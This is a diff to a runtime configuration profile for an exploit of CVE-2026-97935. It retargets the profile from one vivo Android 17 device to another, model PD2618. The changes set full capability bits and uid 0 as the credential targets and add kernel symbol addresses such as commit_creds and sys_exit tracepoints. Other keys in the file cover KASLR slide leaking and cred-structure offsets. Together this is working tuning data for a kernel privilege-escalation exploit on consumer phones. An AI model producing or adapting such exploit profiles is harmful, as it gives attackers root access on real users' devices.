@@ -1,8 +1,8 @@
 # SPDX-License-Identifier: GPL-2.0-only
 # Copyright (C) 2026 CVE-2026-97935 research contributors
 #
-# CVE-2026-97935 runtime profile (adapted for vivo DPD2429 / 6.6.127-g817ec2b044e8)
-# Target: vivo DPD2429, Android 17, kernel 6.6.127-android15-8-g817ec2b044e8-abogki585406832-4k
+# CVE-2026-97935 runtime profile
+# Target: vivo PD2618, Android 17, build PD2618C_A_17.0.11.7.W10
 # Format: key=value, one per line. '#' starts a comment line.
 # Integers accept decimal or 0x-prefixed hexadecimal.
 
@@ -64,7 +64,7 @@ leak.slide_align=0x200000
 leak.slide_max=0x10000000000
 
 # ---- credentials ----
-cap.full=0xe00250007
+cap.full=0x1ffffffffff
 status.cap_eff_field=CapEff:
 status.cap_bnd_field=CapBnd:
 
@@ -255,7 +255,12 @@ gate.kprobe_pre_handler_off=0x40
 gate.tracepoint_funcs_off=0x48
 gate.kprobe_hash_bits=6
 gate.clear_module_probes=1
-cred.uid_target=0xe0005
+cred.uid_target=0x0
 layout.cred.cap_inh=0x30
 layout.cred.cap_amb=0x50
 endgame.kmi=android15-6.6
+symbol.tp_sys_exit=0xffffffc0822f3760
+symbol.probestub_sys_exit=0xffffffc08001a8b8
+symbol.tp_commit_creds=0xffffffc08230d6b0
+symbol.ksys_text_start=0xffffffc080000000
+symbol.ksys_text_end=0xffffffc0810b0000
